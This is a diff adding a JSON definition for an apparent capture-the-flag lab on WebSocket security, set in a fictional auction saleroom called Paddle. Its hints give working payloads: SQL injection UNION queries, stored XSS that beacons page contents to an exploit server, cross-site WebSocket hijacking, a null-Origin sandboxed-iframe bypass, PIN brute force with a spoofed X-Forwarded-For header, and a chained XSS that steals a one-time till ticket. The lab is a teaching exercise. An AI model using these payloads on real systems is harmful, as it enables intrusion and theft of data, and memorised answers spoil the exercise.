@@ -1,0 +1,193 @@
+{
+  "id": "websockets",
+  "order": 250,
+  "title": "WebSockets",
+  "flag_prefix": "ws",
+  "app": "Paddle",
+  "app_kind": "live bidding for a small auction house",
+  "summary": "An auction house whose saleroom is one open line between the browser and the room: bids, searches and questions all travel as small JSON messages. A message type no page sends, a room behind a sign-in that the line never asks for, an invoice by its number, a role the client announces, a search that never met the web filter, a question the clerk's page writes as HTML, a line that takes a cookie from any site, an Origin check that lets null in, a PIN lock tied to a header, and a till behind a cookie, an origin and a ticket.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "a WebSocket server written by hand",
+    "SQLite",
+    "headless Chromium"
+  ],
+  "compose": "websockets",
+  "services": [
+    {
+      "name": "Paddle",
+      "url": "http://127.0.0.1:8440"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8441"
+    }
+  ],
+  "brief": [
+    "Fenwick & Daughters sell the contents of country houses on Thursdays, and Paddle is their saleroom on a screen. A sale happens in real time, so most of Paddle is not pages: the saleroom page opens a WebSocket to /ws and the two sides send each other small JSON messages.",
+    "A WebSocket is one more way in. The same injections, the same missing checks and the same trust in the client travel over it, usually past whatever was put in front of the pages. And it is opened by a browser with the visitor's cookies, from whatever page asks."
+  ],
+  "rules": [
+    "In scope: Paddle on 127.0.0.1:8440, with its lines at ws://127.0.0.1:8440/ws, /ws/phone and /ws/till. The exploit server on localhost:8441 is your own site.",
+    "Flags look like FLAG{ws_xxxxxxxx} and are dealt again for every new container.",
+    "Register to bid: you get a paddle, an invoice and a message from the house. /about says how Paddle is put together, and the scripts of its pages (under /assets/) show what each one says on the line.",
+    "To talk to a line yourself: the console of your browser on a page of Paddle (w = new WebSocket('ws://127.0.0.1:8440/ws'); w.onmessage = e => console.log(e.data); w.send('{\"type\":\"hello\"}')), Burp or Caido, or the small client in the repository: python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws '{\"type\":\"hello\"}'",
+    "Two bidders follow links: Ottoline and Leopold are signed in to Paddle and open the page you send them on the exploit server in a real browser (Chromium), leave it open for five seconds and go. They press nothing.",
+    "Nell, the clerk, does not follow links. She comes to her desk a few seconds after a bidder asks it something, reads the new questions and leaves.",
+    "Broke something? `docker compose restart websockets` puts the saleroom back as it was. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "backstage",
+      "tier": "easy",
+      "points": 100,
+      "title": "Not on the page",
+      "where": "the saleroom line, /ws",
+      "objective": "The saleroom page sends five kinds of message. The room understands more than the page ever says. Lot 7 is sold by 'a gentleman': find out what the house has on file about him.",
+      "hints": [
+        "Read /assets/saleroom.js: where the line is opened, what a message looks like and which types the page sends. Then send a type it does not.",
+        "The room answers an unknown type by pointing at one that lists them all.",
+        "python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws '{\"type\":\"help\"}' '{\"type\":\"consignor\",\"lot\":7}'"
+      ],
+      "technique": "Message types the client never sends",
+      "ref": "#talk"
+    },
+    {
+      "id": "doorman",
+      "tier": "easy",
+      "points": 100,
+      "title": "The porters' board",
+      "where": "/porters, and the line behind it",
+      "objective": "The porters have a board of their own at /porters, and the page sends anybody who is not staff to the sign-in. Read the board anyway: the porters wrote down the code of the loading bay.",
+      "hints": [
+        "The page is guarded. What the page shows does not come from the page: its script, /assets/porters.js, is not guarded, and says where the board comes from.",
+        "The board is a room of the saleroom line. Who checks, on the line, that the one who joins is a porter? Open the line with no cookie at all.",
+        "python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws '{\"type\":\"join\",\"room\":\"porters\"}'"
+      ],
+      "technique": "A socket that asks for no session behind a page that does",
+      "ref": "#who"
+    },
+    {
+      "id": "ledger",
+      "tier": "easy",
+      "points": 100,
+      "title": "Somebody's invoice",
+      "where": "/account, and the line behind it",
+      "objective": "Your invoices are on the page of your paddle. One of the older invoices of the house is for a lot still held in the strong room, and it carries the word the porter wants before handing it over. Read it.",
+      "hints": [
+        "Open /account and read /assets/account.js: the page asks the line for each of your invoices by its number.",
+        "The line wants a bidder (send your pd_session cookie with the handshake) and a number. Nothing says the number has to be one of yours, and numbers go up one at a time.",
+        "python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws -H 'Cookie: pd_session=YOURS' '{\"type\":\"invoice\",\"number\":2206}'  Walk down from your own number until one has a note worth reading."
+      ],
+      "technique": "IDOR in a message field",
+      "ref": "#fields"
+    },
+    {
+      "id": "gavel",
+      "tier": "medium",
+      "points": 200,
+      "title": "The reserves",
+      "where": "the saleroom line, /ws",
+      "objective": "Every lot has a reserve, the price under which it is not sold, and only the auctioneer hears them: the list of types says so. The room has to know who is the auctioneer somehow. Read the reserves, and the password the house uses to buy a lot in.",
+      "hints": [
+        "Ask for the reserves and read the refusal. Then look at the first message the saleroom page sends when the line opens.",
+        "The page says hello and says what it is: role: \"bidder\". The answer repeats it. The room has no other way of knowing.",
+        "python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws '{\"type\":\"hello\",\"role\":\"auctioneer\"}' '{\"type\":\"reserves\"}'"
+      ],
+      "technique": "The message says who you are, and the server believes it",
+      "ref": "#identity"
+    },
+    {
+      "id": "catalogue",
+      "tier": "medium",
+      "points": 200,
+      "title": "As you type",
+      "where": "the search box of the saleroom",
+      "objective": "The catalogue can be searched at /catalogue and in the saleroom, as you type. Somebody tried a quote on the web page in 2019 and a filter has stood in front of it ever since. The catalogue file also holds the bank reference of every seller. Read the one of lot 6.",
+      "hints": [
+        "Try a quote at /catalogue?q=: the filter answers 403. The search box of the saleroom sends its words over the line. Is anything in front of that?",
+        "Send {\"type\":\"search\",\"q\":\"clock%' AND 1=1-- \"} and then the same with 1=2. The query is SQLite, with a LIKE '%...%' around your words, and three columns come back.",
+        "python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws '{\"type\":\"search\",\"q\":\"zzz%'\"'\"' UNION SELECT 1, group_concat(sql), 3 FROM sqlite_master-- \"}'  Then: zzz%' UNION SELECT lot, name, bank_reference FROM sellers-- "
+      ],
+      "technique": "SQL injection over the socket, past the filter of the web page",
+      "ref": "#injection"
+    },
+    {
+      "id": "desk",
+      "tier": "medium",
+      "points": 200,
+      "title": "Ask the desk",
+      "where": "the saleroom, and the clerk's desk",
+      "objective": "Bidders ask the desk questions from the saleroom and Nell, the clerk, reads every one on her own page, /desk, which is for staff. The key cabinet is behind her desk and tonight's code is on that page. Read it.",
+      "hints": [
+        "Ask something from the saleroom page and watch the message that leaves (the Network tab shows the frames of a WebSocket). The form is a text box. The line is not a form.",
+        "Read /assets/desk.js, which is public even though /desk is not: how does the clerk's page write the questions? A question with a tag in it, sent straight over the line, arrives as it was sent.",
+        "python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws -H 'Cookie: pd_session=YOURS' '{\"type\":\"ask\",\"text\":\"<img src=x onerror=\\\"navigator.sendBeacon(`http://localhost:8441/c`, document.body.innerText)\\\">\"}'  Then read the log of the exploit server."
+      ],
+      "technique": "Stored XSS through a message another person's page renders",
+      "ref": "#xss"
+    },
+    {
+      "id": "hijack",
+      "tier": "hard",
+      "points": 300,
+      "title": "Ottoline's locker",
+      "where": "the saleroom line, from another site",
+      "objective": "The house sent Ottoline a message with the word that opens her storage locker. Messages from the house are read over the line, and the line knows a bidder by the cookie of the handshake. Ottoline is signed in and follows links. Read her messages.",
+      "hints": [
+        "A WebSocket is not covered by CORS: any page may open one to any server, and the browser sends that server's cookies with the handshake if their SameSite allows it. /about says why Paddle's cookie travels.",
+        "Whether your page gets anywhere depends on one header of the handshake that the server could look at, and does not. Try it: python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws -H 'Origin: http://localhost:8441' '{\"type\":\"hello\"}'",
+        "Store on the exploit server: <script>const line = new WebSocket('ws://127.0.0.1:8440/ws'); line.onopen = () => line.send('{\"type\":\"inbox\"}'); line.onmessage = e => navigator.sendBeacon('/c', e.data)</script>  Send Ottoline to it and read the log."
+      ],
+      "technique": "Cross-site WebSocket hijacking",
+      "ref": "#hijack"
+    },
+    {
+      "id": "origin",
+      "tier": "hard",
+      "points": 300,
+      "title": "The telephone line",
+      "where": "/ws/phone",
+      "objective": "Telephone bidders leave standing instructions with the house and read them back over a line of their own, /ws/phone, with a small desktop program. This line does look at where a connection comes from: web pages are turned away. Leopold is a telephone bidder, he is signed in to Paddle and he follows links. Read his instructions.",
+      "hints": [
+        "Open the line with different Origin headers and see who gets a 101: your site, Paddle's own address, none at all. /about says what the telephone bidders' program sends.",
+        "A program on a desk sends no Origin, or the word null. A browser can be made to send null too: a page inside <iframe sandbox=\"allow-scripts\"> has no origin of its own.",
+        "Store: <iframe sandbox=\"allow-scripts\" srcdoc=\"<script>const line = new WebSocket('ws://127.0.0.1:8440/ws/phone'); line.onopen = () => line.send(JSON.stringify({type: 'line'})); line.onmessage = e => parent.postMessage(e.data, '*')</script>\"></iframe><script>onmessage = e => navigator.sendBeacon('/c', e.data)</script>  Send Leopold to it."
+      ],
+      "technique": "An Origin check that accepts null, reached from a sandboxed frame",
+      "ref": "#origin"
+    },
+    {
+      "id": "pin",
+      "tier": "hard",
+      "points": 300,
+      "title": "Four digits",
+      "where": "the saleroom line, /ws",
+      "objective": "Major Ashdown, paddle 41, bids by telephone and leaves his commission bids with the house. They are unlocked over the line with his paddle and a PIN of four digits, and three wrong PINs lock the address they came from for ten minutes. Read his commission bids.",
+      "hints": [
+        "Try a wrong PIN: {\"type\":\"unlock\",\"paddle\":41,\"pin\":\"0000\"}. The answer says how many tries are left, and from where.",
+        "The line is behind the web server, so every connection comes from the web server. The address in the answer is read from a header of the handshake that a proxy adds to, and that you can start.",
+        "Three PINs per connection, and a new X-Forwarded-For for each connection: python3 labs/websockets/scripts/ws.py ws://127.0.0.1:8440/ws -H 'X-Forwarded-For: 10.1.2.3' '{\"type\":\"unlock\",\"paddle\":41,\"pin\":\"0000\"}' ...  All ten thousand take seconds with a short script: from ws import Line."
+      ],
+      "technique": "Brute force over the socket, with the lock tied to a header of the handshake",
+      "ref": "#limits"
+    },
+    {
+      "id": "strongroom",
+      "tier": "final",
+      "points": 500,
+      "title": "The strong room",
+      "where": "/ws/till",
+      "objective": "The cashier's till has a line of its own, /ws/till, and it was built with care: it wants the staff cookie, which never leaves Paddle, it only opens from Paddle's own origin, and before anything else it wants a ticket that is good once, for thirty seconds. The till knows the combination of the strong room. Read it.",
+      "hints": [
+        "Nothing of yours can open that line: not your terminal (no staff cookie), not a page of your site (the cookie stays at home and the origin is wrong). Somebody's browser, on a page of Paddle, has all of it. You have already run a script there.",
+        "/assets/till.js is public and shows the whole conversation: fetch /till/ticket, open the line, send the ticket, wait for open, ask for the float. Your script on the clerk's desk can do the same and send you the answer.",
+        "Ask the desk: <img src=x onerror=\"fetch('/till/ticket').then(r=>r.json()).then(t=>{const w=new WebSocket('ws://'+location.host+'/ws/till');w.onopen=()=>w.send(JSON.stringify({type:'ticket',ticket:t.ticket}));w.onmessage=e=>{JSON.parse(e.data).type==='open'?w.send(JSON.stringify({type:'float'})):navigator.sendBeacon('http://localhost:8441/c',e.data)}})\">"
+      ],
+      "technique": "Chain: stored XSS over the socket, then a same-origin socket with the victim's cookie and a one-time ticket",
+      "ref": "#same-site"
+    }
+  ]
+}
